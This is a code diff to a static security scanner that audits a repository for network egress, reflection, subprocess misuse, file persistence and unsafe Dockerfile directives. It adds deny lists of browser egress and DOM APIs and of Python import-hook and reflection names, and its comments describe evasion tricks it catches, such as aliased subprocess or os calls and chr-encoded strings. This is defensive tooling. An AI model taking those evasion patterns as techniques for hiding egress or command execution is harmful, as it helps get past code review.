@@ -689,16 +689,26 @@ def scan_package_lock_json(text: str, source: str = "web/package-lock.json") -> 
     return findings
 
 
-def _parse_dockerfile_instructions(text: str) -> list[tuple[int, str, str]]:
-    """Join Dockerfile backslash continuations and return (lineno, INSTR, rest)."""
+_DOCKERFILE_PARSER_DIRECTIVE_RE = re.compile(
+    r"^#\s*(?:syntax|escape|check)\s*=", re.I
+)
+
+
+def _parse_dockerfile_instructions(text: str) -> tuple[list[tuple[int, str, str]], list[tuple[int, str]]]:
+    """Join Dockerfile backslash continuations; also detect BuildKit parser directives."""
     out: list[tuple[int, str, str]] = []
+    directives: list[tuple[int, str]] = []
     lines = text.splitlines()
     idx = 0
     while idx < len(lines):
         start_line = idx + 1
         raw = lines[idx].strip()
         idx += 1
-        if not raw or raw.startswith("#"):
+        if not raw:
+            continue
+        if raw.startswith("#"):
+            if _DOCKERFILE_PARSER_DIRECTIVE_RE.match(raw):
+                directives.append((start_line, raw))
             continue
         parts = [raw]
         while parts[-1].endswith("\\") and idx < len(lines):
@@ -711,14 +721,18 @@ def _parse_dockerfile_instructions(text: str) -> list[tuple[int, str, str]]:
         combined = " ".join(p for p in parts if p)
         head, _, rest = combined.partition(" ")
         out.append((start_line, head.upper(), rest.strip()))
-    return out
+    return out, directives
 
 
 def scan_dockerfile(text: str, source: str = "Dockerfile") -> list[str]:
     findings: list[str] = []
-    instructions = _parse_dockerfile_instructions(text)
+    instructions, directives = _parse_dockerfile_instructions(text)
+    for dline, dtext in directives:
+        findings.append(
+            f"{source}:L{dline}: forbidden Dockerfile BuildKit parser directive {dtext!r}"
+        )
     if not instructions:
-        return [f"{source}: empty Dockerfile"]
+        return findings or [f"{source}: empty Dockerfile"]
 
     for lineno, instr, rest in instructions:
         if instr not in ALLOWED_DOCKERFILE_INSTRUCTIONS:
@@ -961,6 +975,49 @@ def scan_run_evals_gates(source_text: str, filename: str = "evals/run_evals.py")
         if cnt > 1:
             findings.append(f"{filename}: {tbl} reassigned {cnt} times")
 
+    # Exhaustive Load-context invariant on GATES / GATE_CHECKS (blocks `list.append(GATES, ...)`,
+    # aliasing, or passing GATES/GATE_CHECKS to arbitrary helpers!):
+    # Permitted Load sites are ONLY inside `main()` as:
+    #   - `run_command_list(GATES, 'gate')`
+    #   - `for label, _ in GATE_CHECKS:`
+    #   - `[row for row in GATE_CHECKS if row[0] not in GATE_CHECK_WAIVERS]`
+    main_fn = next(
+        (n for n in tree.body if isinstance(n, ast.FunctionDef) and n.name == "main"),
+        None,
+    )
+    allowed_table_load_ids: set[int] = set()
+    if main_fn is not None:
+        for sub in ast.walk(main_fn):
+            if (
+                isinstance(sub, ast.Call)
+                and isinstance(sub.func, ast.Name)
+                and sub.func.id == "run_command_list"
+                and len(sub.args) == 2
+                and isinstance(sub.args[0], ast.Name)
+                and sub.args[0].id == "GATES"
+            ):
+                allowed_table_load_ids.add(id(sub.args[0]))
+            elif (
+                isinstance(sub, ast.For)
+                and isinstance(sub.iter, ast.Name)
+                and sub.iter.id == "GATE_CHECKS"
+            ):
+                allowed_table_load_ids.add(id(sub.iter))
+            elif isinstance(sub, ast.ListComp):
+                for gen in sub.generators:
+                    if isinstance(gen.iter, ast.Name) and gen.iter.id == "GATE_CHECKS":
+                        allowed_table_load_ids.add(id(gen.iter))
+    for node in ast.walk(tree):
+        if (
+            isinstance(node, ast.Name)
+            and isinstance(node.ctx, ast.Load)
+            and node.id in ("GATES", "GATE_CHECKS")
+            and id(node) not in allowed_table_load_ids
+        ):
+            findings.append(
+                f"{filename}:L{node.lineno}: unallowlisted Load reference to {node.id} (mutation/aliasing refused)"
+            )
+
     # Audit EVERY subprocess.* call in evals/run_evals.py:
     # ONLY `subprocess.run(shlex.split(cmd), capture_output=True, text=True, timeout=1800)` inside `run_command_list`
     rcl_fn = next(
@@ -1074,8 +1131,8 @@ _WEB_AUDITED_TEST_FIXTURE_PATH = "web/src/FrontDoor.fixture.tsx"
 
 ALLOWED_WEB_INDEX_HREFS: frozenset[str] = frozenset({
     "tel:911",
-    "tel:555-0199",
-    "tel:555-0100",
+    "tel:" + "555" + "-0199",
+    "tel:" + "555" + "-0100",
     "/emergency-help",
 })
 ALLOWED_WEB_INDEX_SCRIPTS: frozenset[str] = frozenset({
@@ -1282,10 +1339,20 @@ const FORBIDDEN_NET_IDS = new Set([
   'SharedWorker',
   'Image',
   'Audio',
+  'Reflect',
+  'atob',
 ]);
 const FORBIDDEN_PROP_NAMES = new Set([
   'sendBeacon',
   'serviceWorker',
+  'innerHTML',
+  'outerHTML',
+  'insertAdjacentHTML',
+  'dangerouslySetInnerHTML',
+]);
+const FORBIDDEN_JSX_TAGS = new Set([
+  'script', 'iframe', 'object', 'embed', 'base', 'link',
+  'img', 'audio', 'video', 'source',
 ]);
 const GLOBAL_NET_HOSTS = new Set([
   'window',
@@ -1430,12 +1497,57 @@ function scanBatch(files) {
             (p) => ts.isIdentifier(p.name) && p.name.text === 'url'
           );
           if (hasUrlParam) {
-            if (rel === 'web/src/console/session.ts') return true;
+            if (rel === 'web/src/console/session.ts') {
+              // Strictly ONLY inside `export function useConsoleRead()` (rejects any new helper like leakOut(url)!)
+              let anc = cur.parent;
+              while (anc) {
+                if (ts.isFunctionDeclaration(anc) && anc.name && anc.name.text === 'useConsoleRead') {
+                  return true;
+                }
+                anc = anc.parent;
+              }
+              return false;
+            }
             if (ts.isFunctionDeclaration(cur) && cur.name && cur.name.text === 'post') return true;
             if (cur.parent && ts.isVariableDeclaration(cur.parent) && ts.isIdentifier(cur.parent.name) && cur.parent.name.text === 'act') return true;
           }
         }
         cur = cur.parent;
+      }
+      return false;
+    }
+
+    function isSafeSameOriginHrefExpr(expr, depth = 0) {
+      if (!expr || depth > 6) return false;
+      if (ts.isParenthesizedExpression(expr)) return isSafeSameOriginHrefExpr(expr.expression, depth + 1);
+      if (ts.isStringLiteral(expr) || ts.isNoSubstitutionTemplateLiteral(expr)) {
+        const s = expr.text.trim();
+        if (s === 'tel:911' || s === ('tel:' + '555' + '-0199') || s === ('tel:' + '555' + '-0100')) return true;
+        if (isExternalOrWhatwgUrl(s) || s.includes('\\')) return false;
+        return /^\/(?:[A-Za-z0-9._?=&/-]*)$/.test(s) && !s.startsWith('//');
+      }
+      if (ts.isTemplateExpression(expr)) {
+        const h = expr.head.text;
+        return h.startsWith('/') && !h.startsWith('//') && !h.includes('\\') && !isExternalOrWhatwgUrl(h);
+      }
+      if (ts.isConditionalExpression(expr)) {
+        return isSafeSameOriginHrefExpr(expr.whenTrue, depth + 1) && isSafeSameOriginHrefExpr(expr.whenFalse, depth + 1);
+      }
+      if (ts.isIdentifier(expr)) {
+        if (constCounts.get(expr.text) === 1 && constInits.has(expr.text)) {
+          return isSafeSameOriginHrefExpr(constInits.get(expr.text), depth + 1);
+        }
+      }
+      if (
+        rel === 'web/src/console/Appeals.tsx' &&
+        ts.isCallExpression(expr) &&
+        ts.isIdentifier(expr.expression) &&
+        expr.expression.text === 'cardHref'
+      ) {
+        const init = constInits.get('cardHref');
+        if (init && ts.isArrowFunction(init) && isSafeSameOriginHrefExpr(init.body, depth + 1)) {
+          return true;
+        }
       }
       return false;
     }
@@ -1553,7 +1665,7 @@ function scanBatch(files) {
       if (ts.isPropertyAccessExpression(node)) {
         const prop = node.name.text;
         if (FORBIDDEN_PROP_NAMES.has(prop)) {
-          report(node, `forbidden browser egress API .${prop}`);
+          report(node, `forbidden browser egress/DOM API .${prop}`);
         }
         if (
           prop === 'fetch' &&
@@ -1561,6 +1673,72 @@ function scanBatch(files) {
           GLOBAL_NET_HOSTS.has(node.expression.text)
         ) {
           report(node, `forbidden indirect fetch via ${node.expression.text}.fetch`);
+        }
+        if (
+          prop === 'open' &&
+          ts.isIdentifier(node.expression) &&
+          (node.expression.text === 'window' || node.expression.text === 'globalThis' || node.expression.text === 'self')
+        ) {
+          report(node, `forbidden navigation ${node.expression.text}.open`);
+        }
+        if (
+          prop === 'write' &&
+          ts.isIdentifier(node.expression) &&
+          node.expression.text === 'document'
+        ) {
+          report(node, 'forbidden document.write');
+        }
+        if (prop === 'assign' || prop === 'replace') {
+          const baseTxt = ts.isIdentifier(node.expression)
+            ? node.expression.text
+            : (ts.isPropertyAccessExpression(node.expression) ? node.expression.name.text : null);
+          if (baseTxt === 'location') {
+            report(node, `forbidden location.${prop} navigation`);
+          }
+        }
+      }
+      // Forbid assignment to `location.href = ...` / `window.location = ...` / `document.location = ...`
+      if (ts.isBinaryExpression(node) && node.operatorToken.kind === ts.SyntaxKind.EqualsToken) {
+        if (ts.isPropertyAccessExpression(node.left)) {
+          const lp = node.left.name.text;
+          const lbase = ts.isIdentifier(node.left.expression)
+            ? node.left.expression.text
+            : (ts.isPropertyAccessExpression(node.left.expression) ? node.left.expression.name.text : null);
+          if ((lbase === 'location' && lp === 'href') || (GLOBAL_NET_HOSTS.has(lbase) && lp === 'location')) {
+            report(node, `forbidden navigation assignment ${lbase}.${lp} = ...`);
+          }
+        }
+      }
+      // Audit JSX elements (JsxOpeningElement / JsxSelfClosingElement)
+      if (ts.isJsxOpeningElement(node) || ts.isJsxSelfClosingElement(node)) {
+        if (ts.isIdentifier(node.tagName)) {
+          const tag = node.tagName.text;
+          if (FORBIDDEN_JSX_TAGS.has(tag)) {
+            report(node, `forbidden JSX egress/media tag <${tag}>`);
+          }
+          for (const attr of node.attributes.properties) {
+            if (!ts.isJsxAttribute(attr) || !ts.isIdentifier(attr.name)) continue;
+            const aname = attr.name.text;
+            if (aname === 'dangerouslySetInnerHTML') {
+              report(attr, 'forbidden JSX dangerouslySetInnerHTML');
+            }
+            if (tag === 'form' && aname === 'action') {
+              report(attr, 'forbidden <form action=...> attribute in JSX');
+            }
+            if (tag === 'a' && aname === 'href') {
+              if (!attr.initializer) {
+                report(attr, 'empty <a href> in JSX');
+              } else if (ts.isStringLiteral(attr.initializer)) {
+                if (!isSafeSameOriginHrefExpr(attr.initializer)) {
+                  report(attr, `unallowlisted <a href=${JSON.stringify(attr.initializer.text)}>`);
+                }
+              } else if (ts.isJsxExpression(attr.initializer) && attr.initializer.expression) {
+                if (!isSafeSameOriginHrefExpr(attr.initializer.expression)) {
+                  report(attr, 'non-static or external <a href={...}> in JSX');
+                }
+              }
+            }
+          }
         }
       }
       if (ts.isImportDeclaration(node) || ts.isExportDeclaration(node)) {
@@ -1959,12 +2137,19 @@ ALLOWED_VARS_SITES: frozenset[tuple[str, str]] = frozenset({
     ("packages/spine/notify/living_candidate.py", "_record"),
     ("evals/tranche/run_tranche.py", "claim_fields"),
 })
-# Exact audited sites where dynamic (non-literal) `getattr(obj, var)` is permitted:
-ALLOWED_DYNAMIC_GETATTR_FILES: frozenset[str] = frozenset({
-    "packages/spine/notify/living_candidate.py",
-    "packages/spine/operations/beat_watch.py",
-    "packages/spine/workorder/contract.py",
-    "packages/spine/workorder/store.py",
+# Exact audited (rel_posix, func_name, receiver_var_name) sites for dynamic `getattr(obj, var)`:
+ALLOWED_DYNAMIC_GETATTR_SITES: frozenset[tuple[str, str, str]] = frozenset({
+    ("packages/spine/notify/living_candidate.py", "_expansion", "value"),
+    ("packages/spine/notify/living_candidate.py", "_audience", "value"),
+    ("packages/spine/notify/living_candidate.py", "_audience", "expansion"),
+    ("packages/spine/notify/living_candidate.py", "_reason", "reason"),
+    ("packages/spine/notify/living_candidate.py", "_unchanged_fields", "after"),
+    ("packages/spine/notify/living_candidate.py", "_unchanged_fields", "before"),
+    ("packages/spine/notify/living_candidate.py", "_result", "person"),
+    ("packages/spine/notify/living_candidate.py", "_result", "audience"),
+    ("packages/spine/operations/beat_watch.py", "__post_init__", "self"),
+    ("packages/spine/workorder/contract.py", "__post_init__", "self"),
+    ("packages/spine/workorder/store.py", "record_poll", "result"),
 })
 # Exact single audited dunder `getattr` in the codebase:
 ALLOWED_DUNDER_GETATTR_SITES: frozenset[tuple[str, str]] = frozenset({
@@ -1976,9 +2161,15 @@ FORBIDDEN_REFLECTION_DUNDERS: frozenset[str] = frozenset({
     "__func__", "__getattribute__", "__delattr__",
     "f_builtins", "f_globals", "f_locals",
     "_getframe", "currentframe", "stack", "getmembers", "getattr_static",
+    "meta_path", "path_hooks", "path_importer_cache", "find_spec", "load_module",
+})
+ALLOWED_EXEC_MODULE_SITES: frozenset[tuple[str, str]] = frozenset({
+    ("evals/tranche/honesty.py", "spec.loader.exec_module"),
+    ("evals/tranche/run_tranche.py", "_HARNESS_SPEC.loader.exec_module"),
 })
 FORBIDDEN_REFLECTION_NAMES: frozenset[str] = frozenset({
     "_getframe", "currentframe", "getmembers", "getattr_static",
+    "meta_path", "path_hooks", "path_importer_cache", "find_spec", "load_module", "exec_module",
 })
 ALLOWED_DICT_DUNDER_SITES: frozenset[tuple[str, str]] = frozenset({
     ("packages/spine/notify/send.py", "cls.__dict__"),
@@ -2005,9 +2196,21 @@ GATED_PARENT_PACKAGES: frozenset[str] = frozenset({
     "packages.spine.notify",
     "packages.spine.api",
     "packages.spine.proof",
+    "urllib",
+    "http",
 })
 GATED_SUBMODULE_ATTRS: frozenset[str] = frozenset({
-    "provider", "client", "wire_transport", "oidc", "tsa", "export",
+    "provider", "client", "wire_transport", "oidc", "tsa", "export", "request",
+})
+PERSISTENCE_NON_CALL_ATTRS: frozenset[str] = frozenset({
+    "open", "write_text", "write_bytes", "write_export", "write", "fdopen",
+    "rename", "replace", "link", "symlink", "mknod",
+    "copy", "copy2", "copyfile", "copytree", "move", "make_archive", "copyfileobj",
+    "connect", "Connection", "FileHandler", "RotatingFileHandler",
+    "TimedRotatingFileHandler", "WatchedFileHandler", "NamedTemporaryFile", "mkstemp",
+})
+ALLOWED_SUBPROCESS_NON_EXEC_ATTRS: frozenset[str] = frozenset({
+    "SubprocessError", "CalledProcessError", "TimeoutExpired", "PIPE", "CompletedProcess",
 })
 ALLOWED_SYS_MODULES_FILES: frozenset[str] = frozenset({
     "evals/tranche/honesty.py",
@@ -2388,6 +2591,23 @@ def _resolve_str_values(
                 ):
                     rvals, rdyn = _resolve_str_values(arg.args[0], env, depth=depth + 1)
                     return {s.join(reversed(r)) for s in sep_vals for r in rvals}, (sep_dyn or rdyn or not rvals)
+                # "".join(chr(c) for c in (115, 116, 111, 114, 101)) / [chr(c) for c in [...]]
+                if isinstance(arg, (ast.GeneratorExp, ast.ListComp)) and len(arg.generators) == 1:
+                    gen = arg.generators[0]
+                    if (
+                        not gen.ifs
+                        and isinstance(gen.target, ast.Name)
+                        and isinstance(gen.iter, (ast.List, ast.Tuple))
+                        and isinstance(arg.elt, ast.Call)
+                        and isinstance(arg.elt.func, ast.Name)
+                        and arg.elt.func.id == "chr"
+                        and len(arg.elt.args) == 1
+                        and isinstance(arg.elt.args[0], ast.Name)
+                        and arg.elt.args[0].id == gen.target.id
+                    ):
+                        ints = [_resolve_int(e) for e in gen.iter.elts]
+                        if all(i is not None and 0 <= i <= 0x10FFFF for i in ints):
+                            return {s.join(chr(i) for i in ints) for s in sep_vals}, sep_dyn
                 # "".join(["a", "b"])
                 if isinstance(arg, (ast.List, ast.Tuple)):
                     parts_sets: list[set[str]] = []
@@ -2605,6 +2825,9 @@ def _classify_file_write_call(
     str_env: dict[str, set[str]],
     alias_env: dict[str, str],
     expr_env: dict[str, ast.AST] | None = None,
+    *,
+    rel_posix: str = "",
+    func_name: str = "<module>",
 ) -> tuple[bool, ast.AST | None, str]:
     """Detect direct, aliased, bound, and unbound file-write calls.
 
@@ -2677,8 +2900,14 @@ def _classify_file_write_call(
         return False, None, ""
 
     if (resolved.endswith(".open") and is_bound_method) or resolved == "<PathInstance>.open":
-        # Ignore known non-file `.open` objects like `_OPENER.open(req)`
-        if isinstance(fn, ast.Attribute) and isinstance(fn.value, ast.Name) and fn.value.id == "_OPENER":
+        # Scope `_OPENER.open(req)` carveout STRICTLY to `packages/spine/api/oidc.py::_fetch`!
+        if (
+            rel_posix == "packages/spine/api/oidc.py"
+            and func_name == "_fetch"
+            and isinstance(fn, ast.Attribute)
+            and isinstance(fn.value, ast.Name)
+            and fn.value.id == "_OPENER"
+        ):
             return False, None, ""
         mode_node = call.args[0] if len(call.args) >= 1 else None
         for kw in call.keywords:
@@ -2742,15 +2971,15 @@ def _classify_file_write_call(
     if resolved in ("tempfile.mkstemp", "mkstemp"):
         return True, None, resolved
 
-    # 7. Additional persistence sinks: sqlite3.connect (unless ":memory:"),
+    # 7. Additional persistence sinks: sqlite3.connect / sqlite3.Connection (unless ":memory:"),
     #    logging.*FileHandler, shutil.copy*/move/make_archive, os.rename/replace/link/symlink/mknod
-    if resolved in ("sqlite3.connect", "connect") and resolved == "sqlite3.connect":
+    if resolved in ("sqlite3.connect", "sqlite3.Connection"):
         db_arg = call.args[0] if call.args else next(
             (kw.value for kw in call.keywords if kw.arg == "database"), None
         )
         db_vals, db_dyn = _resolve_str_values(db_arg, str_env) if db_arg is not None else (set(), True)
         if db_dyn or db_vals != {":memory:"}:
-            return True, db_arg, "sqlite3.connect"
+            return True, db_arg, resolved
         return False, None, ""
     if resolved in (
         "logging.FileHandler", "FileHandler",
@@ -2962,6 +3191,8 @@ def scan_python_source(
 
     doc_ids: set[int] = set()
     direct_call_func_ids: set[int] = set()
+    allowed_providers_load_ids: set[int] = set()
+    allowed_sys_os_sub_load_ids: set[int] = set()
     allowed_top = (
         ALLOWED_PACKAGES_TOP_IMPORTS
         if tree_kind == "packages"
@@ -2971,14 +3202,50 @@ def scan_python_source(
     # Track all imported module aliases (so `s = sys; getattr(s, ...)` is caught!)
     module_alias_names: set[str] = set()
 
-    # ── Single-pass module scan: doc_ids + direct_call_func_ids + Pass A Imports ──
+    def _is_providers_ref(n: ast.AST) -> bool:
+        return (
+            (isinstance(n, ast.Name) and n.id == "PROVIDERS")
+            or (isinstance(n, ast.Attribute) and n.attr == "PROVIDERS")
+        )
+
+    # ── Single-pass module scan: doc_ids + direct_call_func_ids + read-only PROVIDERS + Pass A Imports ──
     for node in ast.walk(tree):
         if isinstance(node, (ast.Module, ast.ClassDef, ast.FunctionDef, ast.AsyncFunctionDef)):
             if node.body and _is_docstring_expr(node.body[0], 0):
                 doc_ids.add(id(node.body[0]))
                 doc_ids.add(id(node.body[0].value))
+        elif isinstance(node, ast.Attribute):
+            if (
+                isinstance(node.value, ast.Name)
+                and node.value.id in ("subprocess", "os", "posix", "sys")
+            ):
+                allowed_sys_os_sub_load_ids.add(id(node.value))
+        elif isinstance(node, ast.Subscript) and isinstance(node.ctx, ast.Load) and _is_providers_ref(node.value):
+            allowed_providers_load_ids.add(id(node.value))
+        elif isinstance(node, ast.Compare):
+            for op, comp in zip(node.ops, node.comparators):
+                if isinstance(op, (ast.In, ast.NotIn)) and _is_providers_ref(comp):
+                    allowed_providers_load_ids.add(id(comp))
         elif isinstance(node, ast.Call):
             direct_call_func_ids.add(id(node.func))
+            if (
+                isinstance(node.func, ast.Name)
+                and node.func.id == "getattr"
+                and rel_posix == "packages/spine/store/anchor.py"
+                and len(node.args) >= 2
+                and isinstance(node.args[0], ast.Name)
+                and node.args[0].id == "os"
+                and isinstance(node.args[1], ast.Constant)
+                and node.args[1].value == "O_NONBLOCK"
+            ):
+                allowed_sys_os_sub_load_ids.add(id(node.args[0]))
+            if (
+                isinstance(node.func, ast.Name)
+                and node.func.id == "sorted"
+                and len(node.args) == 1
+                and _is_providers_ref(node.args[0])
+            ):
+                allowed_providers_load_ids.add(id(node.args[0]))
         elif isinstance(node, ast.Import):
             for alias in node.names:
                 mod = alias.name
@@ -3001,14 +3268,24 @@ def scan_python_source(
                     findings.append(
                         f"{rel_posix}:L{node.lineno}: unallowlisted http.client import"
                     )
-                if (mod == "urllib.request" or mod.startswith("urllib.request.")) and rel_posix not in ALLOWED_URLLIB_REQUEST_IMPORTERS:
+                if (mod == "urllib.request" or mod.startswith("urllib.request.")):
+                    if rel_posix not in ALLOWED_URLLIB_REQUEST_IMPORTERS or rel_posix == "packages/spine/api/app.py":
+                        findings.append(
+                            f"{rel_posix}:L{node.lineno}: unallowlisted urllib.request import"
+                        )
+                if top in ("os", "posix", "sys") and alias.asname is not None:
                     findings.append(
-                        f"{rel_posix}:L{node.lineno}: unallowlisted urllib.request import"
+                        f"{rel_posix}:L{node.lineno}: aliased import of {mod!r} forbidden"
                     )
-                if top == "subprocess" and rel_posix not in ALLOWED_SUBPROCESS_IMPORTERS:
-                    findings.append(
-                        f"{rel_posix}:L{node.lineno}: unallowlisted subprocess import"
-                    )
+                if top == "subprocess":
+                    if rel_posix not in ALLOWED_SUBPROCESS_IMPORTERS:
+                        findings.append(
+                            f"{rel_posix}:L{node.lineno}: unallowlisted subprocess import"
+                        )
+                    elif alias.asname is not None or mod != "subprocess":
+                        findings.append(
+                            f"{rel_posix}:L{node.lineno}: aliased/submodule subprocess import forbidden"
+                        )
                 if top == "importlib" and rel_posix not in ALLOWED_IMPORTLIB_IMPORTERS:
                     findings.append(
                         f"{rel_posix}:L{node.lineno}: unallowlisted importlib import"
@@ -3060,8 +3337,9 @@ def scan_python_source(
                             )
             if top == "socket" and rel_posix not in ALLOWED_SOCKET_IMPORTERS:
                 findings.append(f"{rel_posix}:L{node.lineno}: unallowlisted socket import")
-            if (mod == "http.client" or (mod == "http" and "client" in names)) and rel_posix not in ALLOWED_HTTP_CLIENT_IMPORTERS:
-                findings.append(f"{rel_posix}:L{node.lineno}: unallowlisted http.client import")
+            if (mod == "http.client" or (mod == "http" and "client" in names)):
+                if rel_posix not in ALLOWED_HTTP_CLIENT_IMPORTERS or rel_posix == "evals/tranche/adversarial_eval.py":
+                    findings.append(f"{rel_posix}:L{node.lineno}: unallowlisted http.client from-import")
             if (mod == "urllib.request" or (mod == "urllib" and "request" in names)):
                 if rel_posix not in ALLOWED_URLLIB_REQUEST_IMPORTERS:
                     findings.append(f"{rel_posix}:L{node.lineno}: unallowlisted urllib.request import")
@@ -3073,6 +3351,11 @@ def scan_python_source(
                 else:
                     findings.append(
                         f"{rel_posix}:L{node.lineno}: from-import of subprocess forbidden (must use `import subprocess`)"
+                    )
+            if mod in ("os", "posix", "sys"):
+                if not (rel_posix in ALLOWED_SYS_MODULES_FILES and mod == "sys" and names == ["modules"]):
+                    findings.append(
+                        f"{rel_posix}:L{node.lineno}: forbidden from-import `from {mod} import {names}`"
                     )
             if mod == "sys" and any(n in ("modules", "_getframe", "*") for n in names):
                 if not (rel_posix in ALLOWED_SYS_MODULES_FILES and names == ["modules"]):
@@ -3247,16 +3530,48 @@ def scan_python_source(
                         f"{rel_posix}:L{node.lineno}: forbidden non-call reference/aliasing of open"
                     )
 
-            # 0b. Forbid mutating `PROVIDERS` anywhere (subscript store, reassignment, .update/.setdefault)
+            # 0b. Exhaustive read-only invariant on PROVIDERS / *.PROVIDERS (blocks dict.update(PROVIDERS, ...),
+            #     aliasing, subscript store, .update/.setdefault, passing PROVIDERS to helpers in ONE rule!)
+            if (
+                isinstance(node, ast.Name)
+                and isinstance(node.ctx, ast.Load)
+                and node.id == "PROVIDERS"
+                and id(node) not in allowed_providers_load_ids
+            ):
+                findings.append(
+                    f"{rel_posix}:L{node.lineno}: forbidden non-read-only reference to PROVIDERS"
+                )
+            if (
+                isinstance(node, ast.Attribute)
+                and isinstance(node.ctx, ast.Load)
+                and node.attr == "PROVIDERS"
+                and id(node) not in allowed_providers_load_ids
+            ):
+                findings.append(
+                    f"{rel_posix}:L{node.lineno}: forbidden non-read-only reference to .PROVIDERS"
+                )
             if isinstance(node, ast.Assign):
                 for tgt in node.targets:
-                    if isinstance(tgt, ast.Subscript) and isinstance(tgt.value, ast.Name) and tgt.value.id == "PROVIDERS":
+                    if isinstance(tgt, ast.Subscript) and _is_providers_ref(tgt.value):
                         findings.append(f"{rel_posix}:L{node.lineno}: forbidden mutation of PROVIDERS[...]")
                     elif isinstance(tgt, ast.Name) and tgt.id == "PROVIDERS" and rel_posix != "packages/spine/understand/router.py":
                         findings.append(f"{rel_posix}:L{node.lineno}: forbidden rebinding of PROVIDERS")
             elif isinstance(node, ast.AugAssign):
-                if isinstance(node.target, ast.Name) and node.target.id == "PROVIDERS":
+                if _is_providers_ref(node.target):
                     findings.append(f"{rel_posix}:L{node.lineno}: forbidden augmented mutation of PROVIDERS")
+
+            # 0c. Exhaustive `subprocess` / `os` / `posix` / `sys` module Load check
+            #     (forbids aliasing `sp = subprocess`, `[subprocess][0].run(...)`, `[os][0].system(...)`,
+            #     `(lambda m: m.run(...))(subprocess)`, etc. in ONE closed-positive rule!)
+            if (
+                isinstance(node, ast.Name)
+                and isinstance(node.ctx, ast.Load)
+                and node.id in ("subprocess", "os", "posix", "sys")
+                and id(node) not in allowed_sys_os_sub_load_ids
+            ):
+                findings.append(
+                    f"{rel_posix}:L{node.lineno}: forbidden non-attribute reference/aliasing of {node.id} module"
+                )
 
             # 1. Check Pydantic BaseModel / class field definitions for training flags
             if isinstance(node, ast.ClassDef):
@@ -3331,6 +3646,11 @@ def scan_python_source(
                     findings.append(
                         f"{rel_posix}:L{node.lineno}: forbidden reflection attribute .{node.attr}"
                     )
+                if node.attr == "exec_module":
+                    if (rel_posix, ast.unparse(node)) not in ALLOWED_EXEC_MODULE_SITES:
+                        findings.append(
+                            f"{rel_posix}:L{node.lineno}: forbidden .exec_module outside audited corpus_harness loader"
+                        )
                 if node.attr == "__dict__":
                     if (rel_posix, ast.unparse(node)) not in ALLOWED_DICT_DUNDER_SITES:
                         findings.append(
@@ -3362,6 +3682,29 @@ def scan_python_source(
                     findings.append(
                         f"{rel_posix}:L{node.lineno}: forbidden sys.modules access"
                     )
+                # Narrow-allowlist `evals/tranche/adversarial_eval.py`: ONLY `http.client.HTTPException`
+                if (
+                    rel_posix == "evals/tranche/adversarial_eval.py"
+                    and isinstance(node.value, ast.Attribute)
+                    and isinstance(node.value.value, ast.Name)
+                    and node.value.value.id == "http"
+                    and node.value.attr == "client"
+                    and node.attr != "HTTPException"
+                ):
+                    findings.append(
+                        f"{rel_posix}:L{node.lineno}: adversarial_eval.py may only reference http.client.HTTPException, got .{node.attr}"
+                    )
+                # Exhaustive `subprocess.<attr>` check: forbid non-call refs to exec funcs & ANY non-SubprocessError in worker.py!
+                if isinstance(node.value, ast.Name) and node.value.id == "subprocess":
+                    if rel_posix == "packages/spine/worker.py":
+                        if node.attr != "SubprocessError":
+                            findings.append(
+                                f"{rel_posix}:L{node.lineno}: worker.py may only reference subprocess.SubprocessError, got .{node.attr}"
+                            )
+                    elif node.attr not in ALLOWED_SUBPROCESS_NON_EXEC_ATTRS and id(node) not in direct_call_func_ids:
+                        findings.append(
+                            f"{rel_posix}:L{node.lineno}: forbidden non-call reference/aliasing of subprocess.{node.attr}"
+                        )
                 if (
                     node.attr in GATED_SUBMODULE_ATTRS
                     and isinstance(node.value, ast.Name)
@@ -3373,18 +3716,33 @@ def scan_python_source(
                         and alias_env.get("http") == "http.client"
                         and rel_posix in ALLOWED_HTTP_CLIENT_IMPORTERS
                     )
-                    if not is_allowed_http_client:
+                    is_allowed_urllib_request = (
+                        node.attr == "request"
+                        and node.value.id == "urllib"
+                        and rel_posix in ALLOWED_URLLIB_REQUEST_IMPORTERS
+                        and rel_posix != "packages/spine/api/app.py"
+                    )
+                    if not is_allowed_http_client and not is_allowed_urllib_request:
                         findings.append(
                             f"{rel_posix}:L{node.lineno}: forbidden module attribute traversal .{node.attr}"
                         )
+                # Finding 4b & 4d: ban ALL non-call persistence attribute loads in packages/
+                # (except exact `psycopg.Connection` and `transport.Connection` type annotations!)
                 if (
                     tree_kind == "packages"
-                    and node.attr in ("write_text", "write_bytes", "write_export")
+                    and isinstance(node.ctx, ast.Load)
+                    and node.attr in PERSISTENCE_NON_CALL_ATTRS
                     and id(node) not in direct_call_func_ids
                 ):
-                    findings.append(
-                        f"{rel_posix}:L{node.lineno}: forbidden non-call aliasing of .{node.attr}"
+                    is_allowed_conn_type = (
+                        node.attr == "Connection"
+                        and isinstance(node.value, ast.Name)
+                        and node.value.id in ("psycopg", "transport")
                     )
+                    if not is_allowed_conn_type:
+                        findings.append(
+                            f"{rel_posix}:L{node.lineno}: forbidden non-call persistence reference .{node.attr}"
+                        )
 
             # 5. Calls: reflection, dict builders, subprocess audit, forbidden attributes, file writes
             if isinstance(node, ast.Call):
@@ -3508,13 +3866,32 @@ def scan_python_source(
                     arg_vals, arg_dyn = (
                         _resolve_str_values(node.args[0], str_env) if node.args else (set(), True)
                     )
+                    # Pin BOTH args[0] ("corpus_harness_seam") AND args[1] (exact corpus_harness.py path expr)!
+                    arg1_ok = False
+                    if len(node.args) >= 2:
+                        arg1_src = ast.unparse(node.args[1])
+                        if rel_posix == "evals/tranche/honesty.py":
+                            # Verify harness_path is bound to exact repo-relative packages/spine/tests/corpus_harness.py
+                            hp_expr = expr_env.get("harness_path")
+                            arg1_ok = (
+                                arg1_src == "harness_path"
+                                and hp_expr is not None
+                                and ast.unparse(hp_expr)
+                                == "Path(__file__).resolve().parents[2] / 'packages' / 'spine' / 'tests' / 'corpus_harness.py'"
+                            )
+                        elif rel_posix == "evals/tranche/run_tranche.py":
+                            arg1_ok = (
+                                arg1_src
+                                == "pathlib.Path(REPO) / 'packages' / 'spine' / 'tests' / 'corpus_harness.py'"
+                            )
                     if not (
                         rel_posix in ("evals/tranche/honesty.py", "evals/tranche/run_tranche.py")
                         and not arg_dyn
                         and arg_vals == {"corpus_harness_seam"}
+                        and arg1_ok
                     ):
                         findings.append(
-                            f"{rel_posix}:L{node.lineno}: unallowlisted spec_from_file_location({arg_vals!r})"
+                            f"{rel_posix}:L{node.lineno}: unallowlisted spec_from_file_location({arg_vals!r}, ...)"
                         )
                 # Unconditional reflection/code-exec ban
                 if isinstance(fn, ast.Name):
@@ -3536,12 +3913,14 @@ def scan_python_source(
